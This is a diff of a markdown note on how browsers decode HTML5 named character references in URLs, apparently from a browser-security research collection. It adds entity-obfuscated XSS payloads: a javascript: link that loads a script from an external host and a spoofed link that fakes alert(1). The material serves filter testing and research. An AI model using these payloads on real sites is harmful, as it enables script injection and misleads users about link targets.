@@ -6,13 +6,21 @@ Modern browsers turn HTML5 named character references into ASCII when used in UR
 List of character references: https://developers.whatwg.org/named-character-references.html#named-character-references
 
 **Example:** 
-
 ```html
 This sends you to //fi.org/ 
 <a href="&sol;&sol;&filig;.org">CLICKME</a>
 
 Now, even better - guess where that sends you to?
 <a href="&sol;&sol;&Gopf;&Oscr;&order;&gscr;&Laplacetrf;&ee;.&complexes;&ofr;&Mellintrf;">CLICKME</a>
+```
+
+**Crazy Examples:**
+```html
+This executes an alert on all tested browsers. Note the details!
+<a href="javascript&colon;&apos;<script src=/&sol;&ETH;.pw&nvgt;</script&nvgt;&apos;">CLICK</a>
+
+This looks like an alert(1) in Chrome. But it is none. URL and status bar are out of sync.
+<a href="javascript:&aopf;&lscr;&efr;&rfr;&topf;(1)">CLICKME</a>
 ```
 
 Firefox 39
